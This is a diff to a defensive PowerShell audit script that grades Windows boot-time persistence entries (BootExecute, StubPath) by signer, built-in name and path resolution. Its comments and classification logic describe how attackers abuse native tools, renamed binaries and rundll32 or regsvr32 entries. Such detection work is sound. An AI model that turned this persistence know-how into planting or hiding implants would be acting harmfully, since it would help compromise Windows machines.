-    if ($st -ne 'signed') { return @{ Sev = 'CRITICAL'; Line = "[CRITICAL] $run, and it is not validly signed ($($Facts.Status)) (T1547.001)." } }
-    $real = [string]$Facts.RealPath
-    if (-not $real) { $real = $Image }
-    if (Test-StagingText $real) { return @{ Sev = 'CRITICAL'; Line = "[CRITICAL] $run, from a staging path ($(Get-CleanText $real)) (T1547.001)." } }
-    $sys32 = (Join-WinPath $SystemRoot 'System32') + '\'
-    if ($Facts.Microsoft -and $real.StartsWith($sys32, [StringComparison]::OrdinalIgnoreCase)) {
-        return @{ Sev = 'WARNING'; Line = "[WARNING] $run -- signed by $($Facts.CN), but it is not the disk check. Windows servicing can leave a program here while an update waits for a restart: restart, then run the audit again. A native tool does what it is told (autofmt formats a volume), so read the whole entry (T1547.001)." }
+    $tech = '(T1547.001)'
+    if (Test-AutochkEntry $Entry) {
+        if ($st -eq 'signed' -and (Test-MicrosoftSigner ([string]$Facts.CN))) {
+            # Microsoft's own file -- but is it autochk? Another of its native
+            # tools copied over autochk.exe would run under the stock entry.
+            # (A file that carries no built-in name is accepted: what
+            # autochk.exe reports is RECALLED, not measured.)
+            $built = Get-BuiltName $Facts
+            if ($built.Length -gt 0 -and -not (Test-Same $built 'autochk.exe')) { return @{ Sev = 'WARNING'; Line = "[WARNING] $Value entry '$e' is the stock disk-check entry, but the program it runs before Windows starts ($img) was built as '$(Get-CleanText $built)', not as autochk.exe -- another Microsoft tool under the disk check's name. It runs at the NEXT START of Windows: do not restart before you have read this $tech." } }
+            return @{ Sev = 'OK'; Line = "[OK] ${Value}: $e (Windows' boot-time disk check, the stock entry)" }
+        }
+        if ($st -eq 'signed') { return @{ Sev = 'CRITICAL'; Line = "[CRITICAL] $Value entry '$e' is the stock disk-check entry, but the program it runs before Windows starts ($img) is signed by $(Get-CleanText ([string]$Facts.CN)), not by Microsoft $tech." } }
+        if ($st -eq 'unsigned') { return @{ Sev = 'CRITICAL'; Line = "[CRITICAL] $Value entry '$e' is the stock disk-check entry, but the program it runs before Windows starts ($img) is not validly signed ($($Facts.Status)) $tech." } }
+        if ($st -eq 'absent' -or $st -eq 'dir') { return @{ Sev = 'WARNING'; Line = "[WARNING] $Value entry '$e' is the stock disk-check entry, but $img is not on disk -- Windows' own disk check is missing $tech." } }
+        return @{ Sev = 'WARNING'; Line = "[WARNING] $Value entry '$e' is the stock disk-check entry, but the program it runs ($img) could not be verified ($(Get-CleanText ([string]$Facts.Why))) -- not graded $tech." }
     }
-    return @{ Sev = 'WARNING'; Line = "[WARNING] $run -- signed by $($Facts.CN). Antivirus boot-time scanners register here; anything else is persistence (T1547.001)." }
+    if (([string]$Entry).Length -gt $script:MaxBootEntryLength) { return @{ Sev = 'WARNING'; Line = "[WARNING] $Value entry is $(([string]$Entry).Length) characters long -- not parsed; no boot program needs that. It begins: $($e.Substring(0, [Math]::Min(120, $e.Length))) $tech." } }
+    if (([string]$Image).Length -eq 0) { return @{ Sev = 'WARNING'; Line = "[WARNING] $Value entry '$e' names no program this check could read -- read it by hand; Session Manager runs what this value holds before Windows starts $tech." } }
+    $run = "$Value entry '$e' runs $img before Windows starts, as SYSTEM"
+    if (Test-StagingText $Image) { return @{ Sev = 'CRITICAL'; Line = "[CRITICAL] $run, from a staging path $tech." } }
+    if ($st -eq 'notlocal' -or $st -eq 'reparse') { return @{ Sev = 'WARNING'; Line = "[WARNING] $Value entry '$e' names $img, which is not a plain file on a local fixed drive -- not opened by this audit. Session Manager would run it before Windows starts $tech." } }
+    if ($st -eq 'absent' -or $st -eq 'dir') { return @{ Sev = 'WARNING'; Line = "[WARNING] $Value entry '$e' names $img, which is not on disk -- Windows skips it at boot. A leftover of uninstalled software, or an implant whose file was removed or is yet to be dropped $tech." } }
+    if ($st -eq 'unread') { return @{ Sev = 'WARNING'; Line = "[WARNING] $Value entry '$e' names $img, whose file could not be read ($(Get-CleanText ([string]$Facts.Why))) -- not graded $tech." } }
+    if ($st -eq 'unverified') { return @{ Sev = 'WARNING'; Line = "[WARNING] $run, and its signature could not be verified ($(Get-CleanText ([string]$Facts.Why))) $tech." } }
+    if ($st -ne 'signed') { return @{ Sev = 'CRITICAL'; Line = "[CRITICAL] $run, and it is not validly signed ($($Facts.Status)) $tech." } }
+    $real = [string]$Facts.RealPath
+    if ($real.Length -eq 0) { $real = $Image }
+    if (Test-StagingText $real) { return @{ Sev = 'CRITICAL'; Line = "[CRITICAL] $run, from a staging path ($(Get-CleanText $real)) $tech." } }
+    $cn = Get-CleanText ([string]$Facts.CN)
+    if (Test-MicrosoftSigner ([string]$Facts.CN)) {
+        $inSys = Test-InSystemDir $real $SystemRoot
+        # The one Microsoft entry with a known cause, by its exact form
+        # (RECALLED from servicing troubleshooting, not measured).
+        $servicing = (Get-AsciiFold (Join-WinPath (Join-WinPath $SystemRoot 'System32') 'poqexec.exe')) + ' /display_progress \systemroot\winsxs\pending.xml'
+        if ((Test-Same $Value 'SetupExecute') -and (Test-Same (Get-AsciiFold ([string]$Entry).Trim(' ', "`t")) $servicing)) {
+            return @{ Sev = 'WARNING'; Line = "[WARNING] $run -- signed by $cn. This is the entry Windows servicing leaves while an update waits for a restart. If Windows Update says a restart is pending, that restart finishes the update and removes the entry. If no update is pending, find out what put it there before you restart $tech." }
+        }
+        $where = ''
+        if (-not $inSys) { $where = ' It does not sit in System32, where Windows keeps its own boot programs.' }
+        return @{ Sev = 'WARNING'; Line = "[WARNING] $run -- signed by $cn, but it is not the disk check.$where It runs at the NEXT START of Windows: do not restart before you have read the whole entry. A native tool does what it is told (autofmt formats a volume) $tech." }
+    }
+    return @{ Sev = 'WARNING'; Line = "[WARNING] $run -- signed by $cn. Antivirus boot-time scanners register here; anything else is persistence. It runs at the next start of Windows $tech." }
 }
 
 # PURE. The BootExecute family as a whole. $Reads maps each value name to a
@@ -636,11 +949,12 @@ function Get-BootReport {
     $lines = New-Object System.Collections.Generic.List[string]
     $sev = 'OK'; $gap = 'OK'; $hits = New-Object System.Collections.Generic.List[string]
     $n = 0
+    $autochk = Join-WinPath (Join-WinPath $SystemRoot 'System32') 'autochk.exe'
     foreach ($v in $script:BootValues) {
         $r = $Reads[$v]
         if ($null -eq $r) { continue }
         if ($r.State -eq 'nokey') {
-            if ($v -eq 'BootExecute') { $lines.Add("[WARNING] BootExecute check NOT performed -- the Session Manager key ($KeyLabel) is not there. Every Windows has it, so the read did not reach the real key; a program run before Windows starts would go unseen (T1547.001)."); $gap = 'WARNING' }
+            if (Test-Same $v 'BootExecute') { $lines.Add("[WARNING] BootExecute check NOT performed -- the Session Manager key ($KeyLabel) is not there. Every Windows has it, so the read did not reach the real key; a program run before Windows starts would go unseen (T1547.001)."); $gap = 'WARNING' }
             continue
         }
         if ($r.State -eq 'unreadable') {
@@ -648,40 +962,71 @@ function Get-BootReport {
             $gap = 'WARNING'; continue
         }
         if ($r.State -eq 'absent') {
-            if ($v -eq 'BootExecute') { $lines.Add("[INFO] BootExecute value absent -- Windows normally holds 'autocheck autochk *' there, so the boot-time disk check is not registered. Nothing runs from it.") }
+            if (Test-Same $v 'BootExecute') { $lines.Add("[INFO] BootExecute value absent -- Windows normally holds 'autocheck autochk *' there, so the boot-time disk check is not registered. Nothing runs from it.") }
             continue
         }
-        # Windows writes these values as text (REG_MULTI_SZ). Any other kind
-        # is not a form Windows writes, and is not read as a list of bytes.
-        $kind = [string]$r.Kind
-        if ($kind -and @('MultiString', 'String', 'ExpandString') -notcontains $kind) {
-            $lines.Add("[WARNING] $v entry is not text: the value is stored as $kind, which Windows never writes there -- not graded as a program; read it by hand (T1547.001).")
-            $sev = Get-MaxSev $sev 'WARNING'; continue
-        }
-        $entries = @($r.Value | ForEach-Object { [string]$_ } | Where-Object { $_.Trim(' ', "`t") })
-        if ($entries.Count -gt $script:MaxBootEntries) {
-            $lines.Add("[WARNING] $v entry list holds $($entries.Count) entries; only the first $($script:MaxBootEntries) were graded -- Windows keeps one there (T1547.001).")
-            $sev = Get-MaxSev $sev 'WARNING'
-            $entries = @($entries | Select-Object -First $script:MaxBootEntries)
-        }
-        foreach ($e in $entries) {
-            $n++
-            $img = ''
-            $facts = @{ State = 'signed' }
-            if (-not (Test-AutochkEntry $e) -and $e.Length -le $script:MaxBootEntryLength) {
-                $img = Get-NativeImagePath -Entry $e -SystemRoot $SystemRoot
-                if ($img -and -not (Test-StagingText $img)) { $facts = Get-FileFacts $img $Probe $DriveKind }
+        # A fault inside this check must never read as a clean value: it is
+        # named on the value it happened on.
+        try {
+            # Windows writes these values as text (REG_MULTI_SZ). Any other kind
+            # is not a form Windows writes, and is not read as a list of bytes.
+            $kind = [string]$r.Kind
+            if ($kind.Length -gt 0 -and -not (Test-InList $kind @('MultiString', 'String', 'ExpandString'))) {
+                $lines.Add("[WARNING] $v entry is not text: the value is stored as $kind, which Windows never writes there -- not graded as a program; read it by hand (T1547.001).")
+                $sev = Get-MaxSev $sev 'WARNING'; continue
             }
-            $x = Get-BootEntryVerdict -Value $v -Entry $e -Image $img -Facts $facts -SystemRoot $SystemRoot
-            $lines.Add($x.Line)
-            if ($x.Sev -ne 'OK') {
-                $sev = Get-MaxSev $sev $x.Sev
-                if ($img -and @('signed', 'unsigned', 'unverified') -contains [string]$facts.State -and -not (Test-StagingText $img)) { $hits.Add([string]$facts.RealPath) }
+            $entries = @($r.Value | ForEach-Object { [string]$_ } | Where-Object { $_.Trim(' ', "`t").Length -gt 0 })
+            if ($entries.Count -gt $script:MaxBootEntries) {
+                $lines.Add("[WARNING] $v entry list holds $($entries.Count) entries; only the first $($script:MaxBootEntries) were graded -- Windows keeps one there (T1547.001).")
+                $sev = Get-MaxSev $sev 'WARNING'
+                $entries = @($entries | Select-Object -First $script:MaxBootEntries)
+            }
+            foreach ($e in $entries) {
+                $n++
+                $img = ''
+                # Not looked up is 'unread', never 'signed'.
+                $facts = @{ State = 'unread'; Why = 'not looked up' }
+                if (Test-AutochkEntry $e) { $img = $autochk; $facts = Get-FileFacts $img $Probe $DriveKind }
+                elseif ($e.Length -le $script:MaxBootEntryLength) {
+                    $img = Get-NativeImagePath -Entry $e -SystemRoot $SystemRoot
+                    if ($img.Length -gt 0 -and -not (Test-StagingText $img)) { $facts = Get-FileFacts $img $Probe $DriveKind }
+                }
+                $x = Get-BootEntryVerdict -Value $v -Entry $e -Image $img -Facts $facts -SystemRoot $SystemRoot
+                $lines.Add($x.Line)
+                if ($x.Sev -ne 'OK') {
+                    $sev = Get-MaxSev $sev $x.Sev
+                    if ($img.Length -gt 0 -and (Test-InList ([string]$facts.State) @('signed', 'unsigned', 'unverified')) -and -not (Test-StagingText $img)) { $hits.Add([string]$facts.RealPath) }
+                }
+            }
+        } catch {
+            $lines.Add("[WARNING] $v entry list could not be graded -- this check failed on it ($(Get-CleanText (Get-OneLine ([string]$_.Exception.Message)))); read the value by hand (T1547.001).")
+            $sev = Get-MaxSev $sev 'WARNING'
+        }
+    }
+    $cp = Get-CodePointNote @($lines.ToArray())
+    if ($cp.Length -gt 0) { $lines.Add($cp) }
+    if ($sev -eq 'OK' -and $gap -eq 'OK' -and $n -gt 0) { $lines.Add("[OK] BootExecute and its sibling values hold only Windows' own entries ($n graded).") }
+    return @{ Lines = @($lines.ToArray()); Sev = $sev; Gap = $gap; Hits = @($hits.ToArray()) }
+}
+
+# PURE. A StubPath with its %variables% filled in, the way a 64-bit Windows
+# would. A 32-bit PowerShell on a 64-bit Windows is handed the x86 folders
+# for %ProgramFiles% and %CommonProgramFiles%; the 64-bit ones are in
+# %ProgramW6432% and %CommonProgramW6432%, so those are used instead.
+function Expand-StubText {
+    param([string]$Raw)
+    $t = [string]$Raw
+    if ($script:wow64) {
+        foreach ($pair in @(@('%programfiles%', '%ProgramW6432%'), @('%commonprogramfiles%', '%CommonProgramW6432%'))) {
+            for ($n = 0; $n -lt 16; $n++) {
+                $i = Get-IndexOf (Get-AsciiFold $t) ([string]$pair[0])
+                if ($i -lt 0) { break }
+                $t = $t.Substring(0, $i) + [string]$pair[1] + $t.Substring($i + ([string]$pair[0]).Length)
             }
         }
     }
-    if ($sev -eq 'OK' -and $gap -eq 'OK') { $lines.Add("[OK] BootExecute and its sibling values hold only Windows' own entries ($n graded).") }
-    return @{ Lines = @($lines.ToArray()); Sev = $sev; Gap = $gap; Hits = @($hits.ToArray()) }
+    try { $t = [Environment]::ExpandEnvironmentVariables($t) } catch {}
+    return $t
 }
 
 # PURE. The path one CreateProcess try names: a forward slash is a separator
@@ -689,9 +1034,29 @@ function Get-BootReport {
 # that ends in a period has one, an empty one).
 function Get-TryPath {
     param([string]$Prefix)
-    $t = ([string]$Prefix) -replace '/', '\'
-    if ((Get-WinLeaf $t) -notmatch '\.') { $t = $t + '.exe' }
+    $t = ([string]$Prefix).Replace('/', '\')
+    if (-not (Get-WinLeaf $t).Contains('.')) { $t = $t + '.exe' }
     return $t
+}
+
+# PURE. A normalised path with the trailing spaces of its FOLDER names
+# removed. Windows keeps such a space when it looks a folder up (Microsoft,
+# "File path formats on Windows systems": only the end of a path is trimmed),
+# so "<name> /switch" read as a path names a folder "<name> ". Should any
+# layer drop the space after all, the folder is "<name>": both readings are
+# tried, and "nothing runs" is said only when neither is there.
+function Get-SpaceTrimmedPath {
+    param([string]$Path)
+    $p = [string]$Path
+    if ($p -cnotmatch '^[A-Za-z]:\\') { return $p }
+    $segs = @($p.Substring(3) -csplit '\\')
+    $keep = New-Object System.Collections.Generic.List[string]
+    for ($i = 0; $i -lt $segs.Count; $i++) {
+        $seg = [string]$segs[$i]
+        if ($i -lt $segs.Count - 1) { $seg = $seg.TrimEnd(' ') }
+        if ($seg.Length -gt 0) { $keep.Add($seg) }
+    }
+    return ($p.Substring(0, 2) + '\' + ($keep.ToArray() -join '\'))
 }
 
 # PURE (the disk only through Get-FileFacts and Find-OnSearchPath). The
@@ -699,53 +1064,69 @@ function Get-TryPath {
 # whitespace-separated prefix in turn, the first that exists. Returns @{
 #   Shape  found | notfound | notlocal | relative | none
 #   Program, Facts, Rest (what follows the program)
+#   At     which reading was found (0 = the first word, or the quoted name)
+#   Quoted the program was written in quotes
+#   Bare   the first word has no folder
+#   Twin   for a name without a folder: the same name in the OTHER of the
+#          Windows folder and System32 (which one runs depends on what starts
+#          the command)
 #   Tried  every place looked and found absent, in order
 #   Named  the place a reader would call "the program" (for the message)
-#   Bare   the first word has no folder
-#   Unsure a later reading of the line that is not a plain local file, so it
-#          was not opened and cannot be ruled out
+#   Unsure a reading of the line that this check may not open, or a file by
+#          the name as written (no .exe added): "nothing runs" cannot be said
 #   Truncated  the line has more words than are tried
-#   First  the first try, as text }
+#   First  the first try, as text
+#   Full   the program was written with its drive, folders and extension }
+# HOW WINDOWS STARTS A STUBPATH IS NOT MEASURED. These are CreateProcess's
+# rules. Should it go through the shell instead, other files could answer to
+# the same line (a .com or .bat beside the .exe, an App Paths entry); the
+# header and THREAT_MODEL say so, and [OK] is given only to a line whose
+# program is written with its full path and found at its first reading.
 function Resolve-StubProgram {
     param([string]$Line, [scriptblock]$Probe, [scriptblock]$DriveKind, [scriptblock]$Which, [string]$SystemRoot, [string]$SystemDrive)
-    $out = @{ Shape = 'none'; Program = ''; Facts = $null; Rest = ''; Tried = @(); Named = ''; Bare = $false; Unsure = ''; Truncated = $false; First = '' }
+    $out = @{ Shape = 'none'; Program = ''; Facts = $null; Rest = ''; At = -1; Quoted = $false; Bare = $false; Twin = ''
+              Tried = @(); Named = ''; Unsure = ''; UnsureIsFile = $false; Truncated = $false; First = ''; Full = $false }
     $l = ([string]$Line).Trim(' ', "`t")
-    if (-not $l) { return $out }
+    if ($l.Length -eq 0) { return $out }
     $cands = New-Object System.Collections.Generic.List[object]
-    if ($l.StartsWith('"')) {
-        $end = $l.IndexOf('"', 1)
+    if ($l[0] -ceq [char]34) {
+        $end = Get-IndexOf $l '"' 1
         if ($end -lt 2) { return $out }
-        $q = $l.Substring(1, $end - 1).Trim(' ', "`t")
-        if (-not $q) { return $out }
+        $q = $l.Substring(1, $end - 1)
+        if ($q.Trim(' ', "`t").Length -eq 0) { return $out }
         $cands.Add(@{ Pre = $q; Rest = $l.Substring($end + 1); ArgLike = $false })
+        $out.Quoted = $true
     } else {
         $tries = @(Get-CreateProcessTries $l)
         if ($tries.Count -ge $script:MaxTries) { $out.Truncated = $true }
         foreach ($t in $tries) {
             $try = [string]$t.Try
             $pre = $try
-            if (-not $l.StartsWith($try, [StringComparison]::OrdinalIgnoreCase)) { $pre = $try.Substring(0, [Math]::Max(0, $try.Length - 4)) }
+            if (-not (Test-Starts $l $try)) { $pre = $try.Substring(0, [Math]::Max(0, $try.Length - 4)) }
             $cands.Add(@{ Pre = $pre; Rest = $l.Substring([Math]::Min($pre.Length, $l.Length)); ArgLike = [bool]$t.ArgLike })
         }
     }
     if ($cands.Count -eq 0) { return $out }
     $out.First = Get-TryPath ([string]$cands[0].Pre)
-    $out.Bare = ($out.First -notmatch '\\')
+    $out.Bare = (-not $out.First.Contains('\'))
     $out.Shape = 'notfound'
     $tried = New-Object System.Collections.Generic.List[string]
     $named = ''; $lastPlain = ''; $sawArg = $false
+    $sys32 = Join-WinPath $SystemRoot 'System32'
     for ($i = 0; $i -lt $cands.Count; $i++) {
         $c = $cands[$i]
+        $asIs = ([string]$c.Pre).Replace('/', '\')
+        $written = $asIs
         $text = Get-TryPath ([string]$c.Pre)
         if ($c.ArgLike) { $sawArg = $true }
         $path = ''
-        if ($text -match '^\\\\') {
+        if ($text -cmatch '^\\\\') {
             if ($i -eq 0) { $out.Shape = 'notlocal'; $out.Program = $text }
             break
         }
-        if ($text -match '^[A-Za-z]:\\') { $path = $text }
-        elseif ($text -match '^\\') { $path = $SystemDrive.TrimEnd('\') + $text }
-        elseif ($text -match '\\') {
+        if ($text -cmatch '^[A-Za-z]:\\') { $path = $text }
+        elseif ($text -cmatch '^\\') { $path = $SystemDrive.TrimEnd('\') + $text; $asIs = $SystemDrive.TrimEnd('\') + $asIs }
+        elseif ($text.Contains('\')) {
             # A relative path with a folder lands wherever Windows starts the
             # command; this check cannot place it.
             if ($i -eq 0) { $out.Shape = 'relative'; $out.Program = $text }
@@ -756,11 +1137,32 @@ function Resolve-StubProgram {
                 break
             }
             $w = Find-OnSearchPath $text $Which
-            if (-not $w) { [void]$tried.Add($text); continue }
+            if ($w.Length -eq 0) { [void]$tried.Add($text); continue }
             $path = $w
+            $asIs = ''
+            # The same name in the Windows folder AND in System32: the folder
+            # of the program that starts the command is searched first, and
+            # this check does not know which program that is.
+            $wf = Get-AsciiFold (Get-NormalWinPath $w)
+            foreach ($other in @((Join-WinPath $sys32 $text), (Join-WinPath $SystemRoot $text))) {
+                if (Test-Same (Get-AsciiFold $other) $wf) { continue }
+                if ((Test-Same $wf (Get-AsciiFold (Join-WinPath $sys32 $text))) -or (Test-Same $wf (Get-AsciiFold (Join-WinPath $SystemRoot $text)))) {
+                    $fo = Get-FileFacts $other $Probe $DriveKind
+                    if (Test-Present $fo) { $out.Twin = [string]$fo.RealPath }
+                }
+            }
         }
         $f = Get-FileFacts $path $Probe $DriveKind
         $real = [string]$f.RealPath
+        if ($f.State -eq 'absent' -or $f.State -eq 'dir') {
+            # The same reading without a folder name's trailing space.
+            $alt = Get-SpaceTrimmedPath $real
+            if (-not (Test-Same $alt $real)) {
+                $fa = Get-FileFacts $alt $Probe $DriveKind
+                if ($fa.State -eq 'absent' -or $fa.State -eq 'dir') { [void]$tried.Add([string]$fa.RealPath) }
+                else { $f = $fa; $real = [string]$fa.RealPath }
+            }
+        }
         if ($f.State -eq 'reparse') {
             $out.Shape = 'notlocal'; $out.Program = $real; $out.Facts = $f
             break
@@ -771,62 +1173,91 @@ function Resolve-StubProgram {
             # program; one that could exist but may not be opened (a stream,
             # a device) is a place Windows might still run something from.
             if (Test-ImpossibleName $real) { break }
-            if (-not $out.Unsure) { $out.Unsure = $real }
+            if ($out.Unsure.Length -eq 0) { $out.Unsure = $real }
             continue
         }
         if ($f.State -eq 'absent' -or $f.State -eq 'dir') {
             [void]$tried.Add($real)
             if (-not $sawArg) {
                 $lastPlain = $real
-                if (-not $named -and (Get-WinLeaf (([string]$c.Pre) -replace '/', '\')) -match '\.') { $named = $real }
+                if ($named.Length -eq 0 -and (Get-WinLeaf $asIs).Contains('.')) { $named = $real }
+            }
+            # ".exe" was added to a name written without one. A FILE by the
+            # name as written is not what CreateProcess runs, but if Windows
+            # starts the command another way it might be: with one there,
+            # "nothing runs" is not said.
+            if ($asIs.Length -gt 0 -and -not (Test-Same (Get-AsciiFold $asIs) (Get-AsciiFold $text))) {
+                $fb = Get-FileFacts $asIs $Probe $DriveKind
+                if ((Test-Present $fb) -and $out.Unsure.Length -eq 0) { $out.Unsure = [string]$fb.RealPath; $out.UnsureIsFile = $true }
             }
             continue
         }
-        $out.Shape = 'found'; $out.Program = $real; $out.Facts = $f; $out.Rest = [string]$c.Rest
+        $out.Shape = 'found'; $out.Program = $real; $out.Facts = $f; $out.Rest = [string]$c.Rest; $out.At = $i
+        # Written with its drive, its folders and its extension.
+        $out.Full = (($written -cmatch '^[A-Za-z]:\\') -and (Test-Same $written $text))
         break
     }
     $out.Tried = @($tried.ToArray())
-    if (-not $named) { $named = $lastPlain }
-    if (-not $named -and $tried.Count) { $named = $tried[$tried.Count - 1] }
-    if (-not $named) { $named = $out.First }
+    if ($named.Length -eq 0) { $named = $lastPlain }
+    if ($named.Length -eq 0 -and $tried.Count) { $named = $tried[$tried.Count - 1] }
+    if ($named.Length -eq 0) { $named = $out.First }
     $out.Named = $named
     return $out
 }
 
-# PURE. What a program is, for this check. Kind:
-#   scripthost | interpreter | vendor            (any signer)
-#   stock-inert | stock-rundll | stock-regsvr | stock-msi | ms-other
-# Renamed: a Microsoft file whose own version resource names another program
-# -- a host (cmd.exe as helper.exe) anywhere, or any other name on a file in
-# System32 or SysWOW64 (ie4uinit.exe replaced by another signed program).
+# PURE. What a program is, for this check.
+#   Kind     scripthost | interpreter | vendor            (any signer)
+#            stock-inert | stock-rundll | stock-regsvr | stock-msi | ms-other
+#   Renamed  a Microsoft file whose own version resource names another
+#            program: a host (cmd.exe as helper.exe) anywhere, or any other
+#            name on a file at one of the known places.
+#   Sure     the file IS the program its place and name say: signed by its
+#            maker and built under that name. [OK] needs it.
+# MEASURED on the runner 2026-11-28: the System32 programs are built under
+# their own names; Edge's installer as 'setup.exe'; Chrome's chrmstp.exe
+# carries no built-in name at all. Windows Mail is RECALLED.
 function Get-ProgramClass {
     param([string]$Path, $Facts, [string]$SystemRoot)
-    $leaf = (Get-WinLeaf $Path).ToLowerInvariant()
-    $orig = (([string]$Facts.OriginalName).Trim().ToLowerInvariant()) -replace '\.mui$', ''
-    $ms = [bool]$Facts.Microsoft
-    $out = @{ Leaf = $leaf; Name = $leaf; Original = $orig; Renamed = $false; Kind = 'vendor' }
-    $root = [regex]::Escape($SystemRoot.TrimEnd('\'))
-    $pf = [regex]::Escape($SystemRoot.Substring(0, 2)) + '\\Program Files(?: \(x86\))?'
-    $inSys = ($Path -match ('^(?i)' + $root + '\\(?:System32|SysWOW64)\\[^\\]+$'))
-    if ($ms -and $orig -and $orig -ne $leaf -and ($inSys -or $script:HostLeaves -contains $orig)) {
-        $out.Renamed = $true; $out.Name = $orig
+    $pf = Get-AsciiFold ([string]$Path)
+    $leaf = Get-WinLeaf $pf
+    $orig = Get-BuiltName $Facts
+    $ms = Test-MicrosoftSigner ([string]$Facts.CN)
+    $out = @{ Leaf = $leaf; Original = $orig; Renamed = $false; Sure = $false; Kind = 'vendor' }
+    $inSys = Test-InSystemDir $Path $SystemRoot
+    $drive = (Get-AsciiFold $SystemRoot).Substring(0, 2)
+    # What follows "<drive>\program files\" or "...\program files (x86)\".
+    $under = ''
+    foreach ($p in @('\program files\', '\program files (x86)\')) {
+        if (Test-Starts $pf ($drive + $p)) { $under = $pf.Substring(($drive + $p).Length) }
     }
-    if ($script:ScriptHostNames -contains $out.Name -or $script:ScriptHostNames -contains $leaf) { $out.Kind = 'scripthost'; return $out }
+    $isEdge = ($under -cmatch '^microsoft\\edge(?: beta| dev)?\\application\\[0-9.]+\\installer\\setup\.exe\z')
+    $isMail = (Test-Same $under 'windows mail\winmail.exe')
+    $isChrome = ($under -cmatch '^google\\chrome\\application\\[0-9.]+\\installer\\chrmstp\.exe\z')
+    $nameOk = ($orig.Length -gt 0 -and (Test-Same $orig $leaf))
+    if ($ms -and $orig.Length -gt 0 -and -not (Test-Same $orig $leaf) -and ($inSys -or $isEdge -or $isMail -or (Test-InList $orig $script:HostLeaves))) {
+        $out.Renamed = $true
+    }
+    if ((Test-InList $leaf $script:ScriptHostNames) -or (Test-InList $orig $script:ScriptHostNames)) { $out.Kind = 'scripthost'; $out.Sure = ($ms -and $nameOk -and $inSys); return $out }
     if (-not $ms) {
-        if ($leaf -match $script:InterpreterRx) { $out.Kind = 'interpreter'; return $out }
-        if ($Path -match ('^(?i)' + $pf + '\\Google\\Chrome\\Application\\[\d.]+\\Installer\\chrmstp\.exe$') -and [string]$Facts.CN -eq 'Google LLC') { $out.Kind = 'stock-inert' }
+        if (($leaf -cmatch $script:InterpreterRx) -or ($orig -cmatch $script:InterpreterRx)) { $out.Kind = 'interpreter'; return $out }
+        if ($isChrome -and (Test-Same ([string]$Facts.CN) 'Google LLC')) {
+            if (Test-InList $orig @('', 'chrmstp.exe', 'setup.exe')) { $out.Kind = 'stock-inert'; $out.Sure = $true }
+            # Google's signature on another Google program, put where
+            # Chrome's installer belongs.
+            else { $out.Renamed = $true }
+        }
         return $out
     }
     $out.Kind = 'ms-other'
     if ($inSys) {
-        if ($leaf -eq 'ie4uinit.exe' -or $leaf -eq 'unregmp2.exe') { $out.Kind = 'stock-inert' }
-        elseif ($leaf -eq 'rundll32.exe') { $out.Kind = 'stock-rundll' }
-        elseif ($leaf -eq 'regsvr32.exe') { $out.Kind = 'stock-regsvr' }
-        elseif ($leaf -eq 'msiexec.exe') { $out.Kind = 'stock-msi' }
+        if ((Test-Same $leaf 'ie4uinit.exe') -or (Test-Same $leaf 'unregmp2.exe')) { $out.Kind = 'stock-inert' }
+        elseif (Test-Same $leaf 'rundll32.exe') { $out.Kind = 'stock-rundll' }
+        elseif (Test-Same $leaf 'regsvr32.exe') { $out.Kind = 'stock-regsvr' }
+        elseif (Test-Same $leaf 'msiexec.exe') { $out.Kind = 'stock-msi' }
+        $out.Sure = $nameOk
         return $out
     }
-    if ($Path -match ('^(?i)' + $pf + '\\Microsoft\\Edge(?: Beta| Dev)?\\Application\\[\d.]+\\Installer\\setup\.exe$')) { $out.Kind = 'stock-inert'; return $out }
-    if ($Path -match ('^(?i)' + $pf + '\\Windows Mail\\WinMail\.exe$')) { $out.Kind = 'stock-inert'; return $out }
+    if ($isEdge -or $isMail) { $out.Kind = 'stock-inert'; $out.Sure = $nameOk }
     return $out
 }
 
@@ -840,26 +1271,67 @@ function Get-ArgTokens {
     if ((($r.Length - $r.Replace('"', '').Length) % 2) -ne 0) { $out.Ok = $false; $out.Why = 'a quote that is never closed'; return $out }
     $list = New-Object System.Collections.Generic.List[object]
     foreach ($m in [regex]::Matches($r, '(?:[^ \t"]+|"[^"]*")+')) {
-        $list.Add(@{ Text = ($m.Value -replace '"', ''); Quoted = ($m.Value.IndexOf('"') -ge 0); Index = $m.Index })
+        $list.Add(@{ Text = $m.Value.Replace('"', ''); Quoted = $m.Value.Contains('"'); Index = $m.Index })
         if ($list.Count -gt $script:MaxArgTokens) { $out.Ok = $false; $out.Why = "more than $($script:MaxArgTokens) arguments"; return $out }
     }
     $out.Tokens = @($list.ToArray())
     return $out
 }
 
-# PURE. "<dll>,<entry point>" as rundll32 reads it: the DLL is a quoted
-# string, or runs to the first comma and holds no space; the entry point is
-# a name. Tail is whatever follows -- text handed to the entry point, and
-# the entry points that take something (LaunchApplication, RegisterOCX,
-# Control_RunDLL <cpl> ...) run it.
+# PURE. The first argument that is not a plain switch, a switch with a plain
+# value, or a plain word -- or '' when all are. This is all the check can
+# say about arguments whose program it does not know: it cannot tell what a
+# path, a number, an address or a quoted string will be used for.
+function Get-UnaccountedArg {
+    param([string]$Rest)
+    $t = Get-ArgTokens $Rest
+    if (-not $t.Ok) { return [string]$t.Why }
+    foreach ($k in @($t.Tokens)) {
+        $x = [string]$k.Text
+        if ($k.Quoted -or -not (($x -cmatch $script:RxSwitch) -or ($x -cmatch $script:RxWord))) {
+            if ($x.Length -eq 0) { return '""' }
+            return $x
+        }
+    }
+    return ''
+}
+
+# PURE. For a program this check does not know: the first argument that is
+# not a plain switch, a switch with a plain value ("--channel=stable"), or a
+# plain word directly after a bare switch ("--enc utf8", read as its value)
+# -- or '' when all are. A word on its own is where a tool takes what to do
+# or where to connect ("tunnel run <name>", a host), so it is not accounted
+# for.
+function Get-UnaccountedVendorArg {
+    param([string]$Rest)
+    $t = Get-ArgTokens $Rest
+    if (-not $t.Ok) { return [string]$t.Why }
+    $afterBare = $false
+    foreach ($k in @($t.Tokens)) {
+        $x = [string]$k.Text
+        if (-not $k.Quoted -and $x -cmatch $script:RxSwitch) { $afterBare = ($x -cmatch $script:RxPlainSwitch); continue }
+        if (-not $k.Quoted -and $afterBare -and $x -cmatch $script:RxWord) { $afterBare = $false; continue }
+        if ($x.Length -eq 0) { return '""' }
+        return $x
+    }
+    return ''
+}
+
+# PURE. "<dll>,<entry point>" as rundll32 reads it (Microsoft, "RunOnce
+# Registry Key": Rundll32[.exe] DllName,EntryPoint[Arguments] -- no other
+# comma in DllName, default extension .dll, a space before the arguments).
+# The DLL is a quoted string, or runs to the first comma and holds no space;
+# the entry point is a name. Tail is whatever follows: text handed to the
+# entry point, and the entry points that take something (LaunchApplication,
